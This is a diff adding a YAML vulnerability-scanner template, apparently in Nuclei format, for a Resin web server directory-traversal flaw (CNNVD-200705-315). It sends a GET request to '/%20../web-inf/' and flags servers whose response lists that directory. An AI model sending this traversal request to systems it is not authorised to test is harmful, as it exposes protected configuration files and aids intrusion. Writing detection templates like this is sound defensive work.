@@ -1,0 +1,26 @@
+id: resin-cnnvd-200705-315
+info:
+  name: 'resin-cnnvd-200705-315'
+  author: xlens
+  severity: medium
+  reference:
+  - https://www.secpulse.com/archives/39144.html
+  - http://www.cnnvd.org.cn/web/xxk/ldxqById.tag?CNNVD=CNNVD-200705-315
+  tags: xlens-seed
+http:
+- method: GET
+  path:
+  - '{{BaseURL}}/%20../web-inf/'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    words:
+    - / ../web-inf/
+  - type: word
+    part: body
+    words:
+    - Directory of /
